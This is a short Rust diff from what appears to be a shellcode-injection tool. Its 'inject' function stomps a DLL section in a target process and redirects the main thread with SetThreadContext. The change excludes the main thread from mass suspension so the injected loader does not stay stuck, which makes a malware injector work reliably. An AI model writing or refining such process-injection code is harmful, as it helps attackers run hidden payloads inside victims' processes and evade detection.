@@ -352,8 +352,11 @@ pub fn inject(parent_pid: u32, shellcode: &[u8]) -> Result<(), String> {
         // execute code in the DLL section we overwrite.  Suspend every thread
         // in the process now so the stomp + loader execution races nothing.
         // The main thread is already spinning at the OEP infinite loop.
+        // Exempt the main thread — we redirect it via SetThreadContext separately.
+        // Suspending it here increments its count to 2; one resume wouldn't be
+        // enough and the thread would stay suspended indefinitely.
         let suspended_handles = suspend_process_threads(
-            pi.dwProcessId, 0,
+            pi.dwProcessId, pi.dwThreadId,
             dynload::toolhelp32_snapshot().unwrap(),
             fn_t32first, fn_t32next, fn_open_thr, fn_suspend,
         );
